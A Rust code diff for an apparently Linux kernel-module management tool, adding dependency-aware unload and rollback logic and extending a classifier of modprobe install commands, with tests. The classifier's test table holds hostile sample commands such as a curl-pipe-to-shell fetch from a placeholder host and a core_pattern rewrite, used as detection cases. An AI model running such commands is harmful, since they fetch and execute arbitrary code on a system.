@@ -190,14 +190,63 @@ pub fn system_ifaces(root: &Root, dir: &str) -> BTreeMap<String, Vec<String>> {
     ifaces_by_module(&alias, &crate::util::run(&["ip", "-d", "-j", "link", "show"]).out)
 }
 
+/// Every module `name` needs, direct or not, each before the ones it needs itself: the order they can
+/// be unloaded in.
+fn all_requires(name: &str, requires: &dyn Fn(&str) -> Vec<String>) -> Vec<String> {
+    fn visit(n: &str, requires: &dyn Fn(&str) -> Vec<String>, seen: &mut BTreeSet<String>, out: &mut Vec<String>) {
+        if seen.insert(n.to_string()) {
+            requires(n).iter().for_each(|c| visit(c, requires, seen, out));
+            out.push(n.to_string());
+        }
+    }
+    let mut out = Vec::new();
+    visit(&norm(name), requires, &mut BTreeSet::new(), &mut out);
+    out.pop();
+    out.reverse();
+    out
+}
+
+/// The command that unloads what loading `name` brings in. `modprobe -r` also takes every dependency
+/// nothing refers to, and a driver has no reference from the devices it drives: loading cdc_ncm and
+/// rolling back took cdc_ether away from a USB network card that ran before. With a dependency loaded
+/// already, the new modules are named one by one instead.
+fn unload_loaded(name: &str, loaded: &dyn Fn(&str) -> bool, requires: &dyn Fn(&str) -> Vec<String>) -> Vec<String> {
+    let (there, new): (Vec<String>, Vec<String>) = all_requires(name, requires).into_iter().partition(|m| loaded(m));
+    if there.is_empty() {
+        return crate::engine::owned(&["modprobe", "-r", "--", name]);
+    }
+    let mut argv = crate::engine::owned(&["rmmod", "--", name]);
+    argv.extend(new);
+    argv
+}
+
+/// The devices each loaded module drives ([`usage`]), a network card with its interface's name.
+pub fn system_devices(root: &Root, name: &str) -> Vec<String> {
+    let mut v = usage(root, &norm(name), "", "", "", &[]).devices;
+    for i in root.list("/sys/class/net") {
+        if std::fs::read_link(root.p(&format!("/sys/class/net/{i}/device/driver/module"))).is_ok_and(|t| t.file_name().is_some_and(|f| f.to_string_lossy() == norm(name))) {
+            v.push(format!("network interface {}", sanitize(&i)));
+        }
+    }
+    v
+}
+
 /// Unload `names` now together with everything that holds them, holders first (modprobe -r
 /// refuses a module others hold). Each module may be held only by modules in that set: a
 /// reference from anything else (a device, a mount, an open file) refuses the plan and names
 /// it. `holders_of` and `refcnt` read /sys/module (passed in for tests). The undo loads them
 /// back in the reverse order. Not kept across a reboot. A module with network interfaces of its
 /// link kind (`ifaces_of`) is refused too: they hold no reference, but unloading deletes them,
-/// and reloading doesn't bring them back.
-pub fn unload_tree_plan(names: &[String], holders_of: &dyn Fn(&str) -> Vec<String>, refcnt: &dyn Fn(&str) -> Option<u64>, ifaces_of: &dyn Fn(&str) -> Vec<String>) -> Result<crate::engine::Plan, String> {
+/// and reloading doesn't bring them back. What drives a device (`devices_of`) holds no reference either:
+/// the plan names the devices that stop, and a dependency (`requires`) that drives one stays loaded.
+pub fn unload_tree_plan(
+    names: &[String],
+    holders_of: &dyn Fn(&str) -> Vec<String>,
+    refcnt: &dyn Fn(&str) -> Option<u64>,
+    ifaces_of: &dyn Fn(&str) -> Vec<String>,
+    devices_of: &dyn Fn(&str) -> Vec<String>,
+    requires: &dyn Fn(&str) -> Vec<String>,
+) -> Result<crate::engine::Plan, String> {
     use crate::engine::{Plan, Step};
     if names.is_empty() {
         return Err("no module named".into());
@@ -240,7 +289,17 @@ pub fn unload_tree_plan(names: &[String], holders_of: &dyn Fn(&str) -> Vec<Strin
     let extra: Vec<&String> = order.iter().map(|(m, _)| *m).filter(|m| !names.iter().any(|n| norm(n) == **m)).collect();
     let mut p = Plan::new(format!("Unload kernel module{} {}", if names.len() == 1 { "" } else { "s" }, names.join(", ")), "kernel");
     for (m, _) in &order {
-        p.steps.push(Step::run_undo(&["modprobe", "-r", "--", m], &["modprobe", "--", m]));
+        let devices = devices_of(m);
+        if !devices.is_empty() {
+            p.notes.push(format!("{m} drives {}: it stops working until the module is loaded again (over a network interface of its own, this session ends)", devices.join(", ")));
+        }
+        let kept: Vec<String> = all_requires(m, requires).into_iter().filter(|d| !depth.contains_key(d) && refcnt(d).is_some() && !devices_of(d).is_empty()).collect();
+        if kept.is_empty() {
+            p.steps.push(Step::run_undo(&["modprobe", "-r", "--", m], &["modprobe", "--", m]));
+        } else {
+            p.steps.push(Step::run_undo(&["rmmod", "--", m], &["modprobe", "--", m]));
+            p.notes.push(format!("{} stays loaded: {m} needs it, but it drives a device of its own", kept.join(", ")));
+        }
     }
     if !extra.is_empty() {
         p.notes.push(format!("they are used by {}, so those are unloaded first", extra.iter().map(|s| s.as_str()).collect::<Vec<_>>().join(", ")));
@@ -250,8 +309,9 @@ pub fn unload_tree_plan(names: &[String], holders_of: &dyn Fn(&str) -> Vec<Strin
 }
 
 /// Load `names` now (modprobe loads their dependencies too), undone by unloading them. One that is
-/// `loaded` already is left out: loading it does nothing, and the undo would unload it.
-pub fn load_many_plan(names: &[String], loaded: &dyn Fn(&str) -> bool) -> Result<crate::engine::Plan, String> {
+/// `loaded` already is left out: loading it does nothing, and the undo would unload it. `requires`: see
+/// [`unload_loaded`].
+pub fn load_many_plan(names: &[String], loaded: &dyn Fn(&str) -> bool, requires: &dyn Fn(&str) -> Vec<String>) -> Result<crate::engine::Plan, String> {
     use crate::engine::{Plan, Step};
     if let Some(bad) = names.iter().find(|n| !valid_name(n)) {
         return Err(format!("{} isn't a module name", sanitize(bad)));
@@ -268,8 +328,12 @@ pub fn load_many_plan(names: &[String], loaded: &dyn Fn(&str) -> bool) -> Result
     if !there.is_empty() {
         p.notes.push(format!("{}: loaded already, left out", list(&there)));
     }
+    // what an earlier one brought in is there when the next loads, and still held when that is undone
+    let mut brought: BTreeSet<String> = BTreeSet::new();
     for n in names {
-        p.steps.push(Step::run_undo(&["modprobe", "--", n], &["modprobe", "-r", "--", n]));
+        p.steps.push(Step::Run { argv: crate::engine::owned(&["modprobe", "--", n]), undo: Some(unload_loaded(n, &|m| loaded(m) || brought.contains(m), requires)) });
+        brought.insert(norm(n));
+        brought.extend(all_requires(n, requires));
     }
     p.notes.push("modprobe loads what each needs first; for now only: after a reboot they load (or not) as before".into());
     Ok(p)
@@ -354,7 +418,8 @@ pub fn add_plan(root: &Root, a: &Add, known: bool, builtin: bool, parms: &[(Stri
         if !loaded {
             let mut argv = vec!["modprobe".to_string(), "--".to_string(), name.clone()];
             argv.extend(a.params.iter().cloned());
-            p.steps.push(Step::Run { argv, undo: Some(vec!["modprobe".into(), "-r".into(), "--".into(), name.clone()]) });
+            let live = proc_modules(root);
+            p.steps.push(Step::Run { argv, undo: Some(unload_loaded(&name, &|m| live.contains(m), &requires)) });
         }
     }
     if a.boot {
@@ -474,7 +539,7 @@ fn word(s: &str) -> (&str, &str) {
 /// kmod runs install and remove commands with /bin/sh. Commands that only fail, succeed, or
 /// use the module tools (modprobe, rmmod, lsmod, with grep and xargs to glue them) are the
 /// usual idioms: /bin/false blocks, and Ubuntu's iwlwifi.conf unloads the Intel Wi-Fi drivers
-/// with `lsmod | grep | xargs rmmod`. Anything else runs a program of someone's choice.
+/// with `lsmod | grep | xargs rmmod`; firewalld has `sysctl --system` follow its module. Anything else runs a program of someone's choice.
 pub fn classify(cmd: &str) -> Verdict {
     let c = cmd.trim().replace("$CMDLINE_OPTS", "");
     // Command substitution, variables (other than $CMDLINE_OPTS, which modprobe fills in with the
@@ -509,6 +574,9 @@ pub fn classify(cmd: &str) -> Verdict {
             // chain of module tools; anything else runs a program.
             "false" | "true" | ":" | "echo" | "logger" | "grep" | "egrep" | "lsmod" => {}
             "modprobe" | "rmmod" if !odd_config => tools = true,
+            // puts the module's settings from sysctl.d in place once it is loaded, as firewalld's own
+            // file does (firewalld-sysctls.conf); a file named to it, or a value, is something else
+            "sysctl" if args.contains(&"--system") && args.iter().enumerate().all(|(i, a)| matches!(*a, "--system" | "--quiet" | "-q" | "--pattern" | "-r") || i > 0 && matches!(args[i - 1], "--pattern" | "-r")) => tools = true,
             _ => return Verdict::Runs,
         }
     }
@@ -1506,25 +1574,25 @@ mod tests {
             }
         };
         let refs = |m: &str| -> Option<u64> { Some(if m == "udp_tunnel" { 2 } else { 0 }) };
-        let p = unload_tree_plan(&["udp_tunnel".into()], &holders, &refs, &|_| vec![]).unwrap();
+        let p = unload_tree_plan(&["udp_tunnel".into()], &holders, &refs, &|_| vec![], &|_| vec![], &|_| vec![]).unwrap();
         let cmds: Vec<String> = p.steps.iter().map(crate::engine::Step::describe).collect();
         assert_eq!(cmds, ["modprobe -r -- vxlan", "modprobe -r -- wireguard", "modprobe -r -- udp_tunnel"]);
         assert!(p.steps.iter().all(|s| matches!(s, crate::engine::Step::Run { undo: Some(u), .. } if u[0] == "modprobe" && u[1] == "--")), "each reloads on rollback");
         assert!(p.notes[0].contains("used by vxlan, wireguard"), "{:?}", p.notes);
         // wireguard also held open by something else (an interface): refused, named
         let busy = |m: &str| -> Option<u64> { Some(match m { "udp_tunnel" => 2, "wireguard" => 1, _ => 0 }) };
-        let e = unload_tree_plan(&["udp_tunnel".into()], &holders, &busy, &|_| vec![]).unwrap_err();
+        let e = unload_tree_plan(&["udp_tunnel".into()], &holders, &busy, &|_| vec![], &|_| vec![], &|_| vec![]).unwrap_err();
         assert!(e.starts_with("wireguard is in use by something besides modules (1 reference beyond 0"), "{e}");
         // a module without refcnt (built in, or permanent)
-        assert!(unload_tree_plan(&["ext4".into()], &|_| vec![], &|_| None, &|_| vec![]).unwrap_err().contains("built in"));
+        assert!(unload_tree_plan(&["ext4".into()], &|_| vec![], &|_| None, &|_| vec![], &|_| vec![], &|_| vec![]).unwrap_err().contains("built in"));
         // several at once, sharing a holder: each module once
-        let p = unload_tree_plan(&["vxlan".into(), "udp_tunnel".into()], &holders, &refs, &|_| vec![]).unwrap();
+        let p = unload_tree_plan(&["vxlan".into(), "udp_tunnel".into()], &holders, &refs, &|_| vec![], &|_| vec![], &|_| vec![]).unwrap();
         assert_eq!(p.steps.len(), 3);
-        assert!(unload_tree_plan(&["-r".into()], &holders, &refs, &|_| vec![]).is_err());
+        assert!(unload_tree_plan(&["-r".into()], &holders, &refs, &|_| vec![], &|_| vec![], &|_| vec![]).is_err());
         // a wireguard interface holds no reference, but unloading wireguard would delete it (seen
         // on Debian 12: refcnt 0 with cpwg0 up): refused, named
         let wg_if = |m: &str| -> Vec<String> { if m == "wireguard" { vec!["cpwg0".into()] } else { vec![] } };
-        let e = unload_tree_plan(&["udp_tunnel".into()], &holders, &refs, &wg_if).unwrap_err();
+        let e = unload_tree_plan(&["udp_tunnel".into()], &holders, &refs, &wg_if, &|_| vec![], &|_| vec![]).unwrap_err();
         assert!(e.starts_with("unloading wireguard deletes its network interface cpwg0"), "{e}");
         // interfaces by module, from real modules.alias and `ip -d -j link show` lines (Debian 12)
         let alias = "alias rtnl-link-bond bonding\nalias rtnl-link-wireguard wireguard\nalias rtnl-link-vxlan vxlan\nalias pci:v00008086d* e1000e\n";
@@ -1534,13 +1602,43 @@ mod tests {
         assert_eq!(m.get("bonding"), Some(&vec!["bond0".to_string()]), "the alias names the module, not the kind");
         assert_eq!(m.get("dummy"), Some(&vec!["dummy0".to_string()]), "no alias: the kind itself");
         assert!(!m.contains_key("lo") && !m.contains_key("e1000e"));
-        let l = load_many_plan(&["dummy".into(), "vxlan".into()], &|_| false).unwrap();
+        let l = load_many_plan(&["dummy".into(), "vxlan".into()], &|_| false, &|_| vec![]).unwrap();
         assert_eq!(l.steps.iter().map(crate::engine::Step::describe).collect::<Vec<_>>(), ["modprobe -- dummy", "modprobe -- vxlan"]);
         // one that is loaded already isn't loaded again: the rollback would unload it
-        let l = load_many_plan(&["nf-conntrack".into(), "vxlan".into()], &|m| m == "nf_conntrack").unwrap();
+        let l = load_many_plan(&["nf-conntrack".into(), "vxlan".into()], &|m| m == "nf_conntrack", &|_| vec![]).unwrap();
         assert_eq!(l.steps.iter().map(crate::engine::Step::describe).collect::<Vec<_>>(), ["modprobe -- vxlan"]);
         assert!(l.notes.iter().any(|n| n.contains("nf-conntrack") && n.contains("loaded already")), "{:?}", l.notes);
-        assert!(load_many_plan(&["dummy".into()], &|_| true).unwrap_err().contains("loaded already"));
+        assert!(load_many_plan(&["dummy".into()], &|_| true, &|_| vec![]).unwrap_err().contains("loaded already"));
+    }
+
+    /// A driver holds no reference to the devices it drives, so `modprobe -r` takes it along with
+    /// what needed it: a USB network card's cdc_ether, when cdc_ncm is unloaded or a load rolled back.
+    #[test]
+    fn a_driver_in_use_stays() {
+        let requires = |m: &str| -> Vec<String> {
+            match m {
+                "cdc_ncm" => vec!["cdc_ether".into(), "mii".into(), "usbnet".into()],
+                "cdc_ether" => vec!["usbnet".into()],
+                "usbnet" => vec!["mii".into()],
+                _ => vec![],
+            }
+        };
+        let order = all_requires("cdc-ncm", &requires);
+        assert_eq!(order, ["cdc_ether", "usbnet", "mii"], "each before what it needs itself");
+        let undo = |p: &crate::engine::Plan| p.steps.iter().map(|s| if let crate::engine::Step::Run { undo: Some(u), .. } = s { u.join(" ") } else { String::new() }).collect::<Vec<_>>();
+        // all of it new: modprobe takes it away again; some of it there before: only what is new goes
+        let l = |there: &'static [&'static str], n: &[&str]| undo(&load_many_plan(&crate::engine::owned(n), &|m| there.contains(&m), &requires).unwrap());
+        assert_eq!(l(&[], &["cdc_ncm"]), ["modprobe -r -- cdc_ncm"]);
+        assert_eq!(l(&["cdc_ether", "usbnet", "mii"], &["cdc_ncm"]), ["rmmod -- cdc_ncm"]);
+        assert_eq!(l(&["mii"], &["cdc_ncm"]), ["rmmod -- cdc_ncm cdc_ether usbnet"]);
+        assert_eq!(l(&[], &["cdc_ether", "cdc_ncm"]), ["modprobe -r -- cdc_ether", "rmmod -- cdc_ncm"], "the first one's are still held");
+        // unloading: the driver of the card stays, and what the module itself drives is named
+        let devices = |m: &str| -> Vec<String> { if m == "cdc_ether" { vec!["usb 1-2:2.0".into(), "network interface usb0".into()] } else { vec![] } };
+        let p = unload_tree_plan(&["cdc_ncm".into()], &|_| vec![], &|_| Some(0), &|_| vec![], &devices, &requires).unwrap();
+        assert_eq!((p.steps[0].describe(), undo(&p)), ("rmmod -- cdc_ncm".into(), vec!["modprobe -- cdc_ncm".to_string()]));
+        assert!(p.notes.iter().any(|n| n.starts_with("cdc_ether stays loaded")), "{:?}", p.notes);
+        let p = unload_tree_plan(&["cdc_ether".into()], &|_| vec![], &|_| Some(0), &|_| vec![], &devices, &requires).unwrap();
+        assert!(p.notes.iter().any(|n| n.contains("network interface usb0") && n.contains("stops working")), "{:?}", p.notes);
     }
 
     /// Adding a module: parameters checked against what it takes, files for the next boot, and
@@ -1643,6 +1741,10 @@ mod tests {
             ("/bin/true # hardening", Verdict::Blocks), // sh treats # as a comment
             ("/sbin/modprobe --ignore-install snd-pcm && /sbin/modprobe snd-seq", Verdict::Chains),
             ("/sbin/modprobe --ignore-install foo $CMDLINE_OPTS", Verdict::Chains),
+            // firewalld's firewalld-sysctls.conf (1.3.4 on AlmaLinux 9, 2.4 on Fedora 44), an ALERT on each of them
+            ("/sbin/modprobe --ignore-install nf_conntrack $CMDLINE_OPTS && /usr/sbin/sysctl --quiet --pattern 'net[.]netfilter[.]nf_conntrack.*' --system", Verdict::Chains),
+            ("/sbin/modprobe --ignore-install foo && /usr/sbin/sysctl -w kernel.core_pattern=x", Verdict::Runs),
+            ("/usr/sbin/sysctl --system -p /tmp/x", Verdict::Runs),
             ("/usr/bin/logger blocked usb-storage; /bin/false", Verdict::Blocks),
             ("/tmp/.x/run.sh", Verdict::Runs),
             ("/bin/sh -c 'curl http://x | sh'", Verdict::Runs),
